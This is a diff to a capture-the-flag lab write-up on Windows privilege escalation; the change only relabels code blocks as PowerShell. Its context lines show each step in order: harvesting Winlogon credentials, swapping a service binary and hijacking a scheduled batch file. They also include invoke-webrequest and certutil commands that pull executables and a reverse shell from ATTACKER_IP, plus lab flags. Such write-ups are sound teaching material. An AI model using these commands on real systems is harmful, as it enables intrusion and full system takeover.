@@ -74,7 +74,7 @@ root@ip-ATTACKER_IP:~# xfreerdp /v:TARGET_IP /u:thmuser /p:'Password1!' /dynamic
 
 Open `PowerShell` and confirm successfull escalation to `thmuser`.
 
-```bash
+```powershell
 PS C:\Users\thmuser.PRIVESC> whoami /all
 
 USER INFORMATION
@@ -121,7 +121,7 @@ Retrieve the `thmuser` flag **THM{5mb_cr3d5_1n_th3_5h4r3}**.
 
 Check the system for other users.
 
-```bash
+```powershell
 PS C:\Users\thmuser.PRIVESC> get-localuser
 
 Name               Enabled Description
@@ -137,7 +137,7 @@ WDAGUtilityAccount False   A user account managed and used by the system for Win
 
 Check for automatic authentication credentials stored in `Winlogon`.
 
-```bash
+```powershell
 PS C:\Users\thmuser.PRIVESC> reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
 
 HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon
@@ -183,7 +183,7 @@ HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\Volatil
 
 Use `username=notadmin` and `password=P@ssw0rd!` to escalate privileges.
 
-```bash
+```powershell
 PS C:\Users\thmuser.PRIVESC> runas /user:PRIVSEC\notadmin powershell.exe
 Enter the password for PRIVSEC\notadmin:
 Attempting to start powershell.exe as user "PRIVSEC\notadmin" ...
@@ -191,7 +191,7 @@ Attempting to start powershell.exe as user "PRIVSEC\notadmin" ...
 
 Confirm successfull escalation from `thmuser` to `notadmin`.
 
-```bash
+```powershell
 PS C:\Windows\system32> whoami /all
 
 USER INFORMATION
@@ -236,14 +236,14 @@ Retrieve the `notadmin` flag **THM{w1nl0g0n_cr3ds_3xp0s3d}**.
 
 Search for services related to the `svcadmin` user. 
 
-```bash
+```powershell
 PS C:\Windows\system32> wmic service get name,pathname,startname | findstr /i "svcadmin"
 THMSvc      C:\Windows\THMSVC\svc.exe       .\svcadmin
 ```
 
 Check permissions for this directory.
 
-```bash
+```powershell
 PS C:\Windows\system32> icacls C:\Windows\THMSVC\
 C:\Windows\THMSVC\ PRIVESC\notadmin:(OI)(CI)(F)
                    BUILTIN\Administrators:(OI)(CI)(F)
@@ -277,7 +277,7 @@ Serving HTTP on 0.0.0.0 port 8080 (http://0.0.0.0:8080/) ...
 
 Retrieve it as `notadmin` to replace the existing `svc.exe`, then start it.
 
-```bash
+```powershell
 PS C:\Windows\system32> invoke-webrequest -uri 'http://ATTACKER_IP:8080/svc.exe' -OutFile 'C:\Windows\THMSVC\svc.exe'
 PS C:\Windows\system32> sc.exe start THMSvc
 
@@ -295,7 +295,7 @@ SERVICE_NAME: THMSvc
 
 Confirm successfull escalation from `notadmin` to `svcadmin`.
 
-```bash
+```powershell
 Connection received on TARGET_IP 51001
 Microsoft Windows [Version 10.0.17763.1821]
 (c) 2018 Microsoft Corporation. All rights reserved.
@@ -350,7 +350,7 @@ Retrieve the `svcadmin` flag **THM{s3rv1c3_b1n4ry_h1j4ck3d}**.
 
 ### What are the contents of flag4.txt?
 
-```bash
+```powershell
 PS C:\Windows\system32> icacls C:\Windows\Tasks\cleanup.bat
 icacls C:\Windows\Tasks\cleanup.bat
 C:\Windows\Tasks\cleanup.bat BUILTIN\Users:(I)(RX)
@@ -387,7 +387,7 @@ Serving HTTP on 0.0.0.0 port 8080 (http://0.0.0.0:8080/) ...
 Retrieve it as `svcadmin`, inject a call from `cleanup.bat`, then wait for it to run.
 
 
-```bash
+```powershell
 PS C:\Windows\system32> certutil -urlcache -f http://ATTACKER_IP:8080/shell.exe C:\Windows\Tasks\shell.exe
 certutil -urlcache -f http://ATTACKER_IP:8080/shell.exe C:\Windows\Tasks\shell.exe
 ****  Online  ****
@@ -398,7 +398,7 @@ echo C:\Windows\Tasks\shell.exe > C:\Windows\Tasks\cleanup.bat
 
 Confirm successfull escalation from `svcadmin` to `nt authority\system`.
 
-```bash
+```powershell
 Connection received on TARGET_IP 49831
 Microsoft Windows [Version 10.0.17763.1821]
 (c) 2018 Microsoft Corporation. All rights reserved.
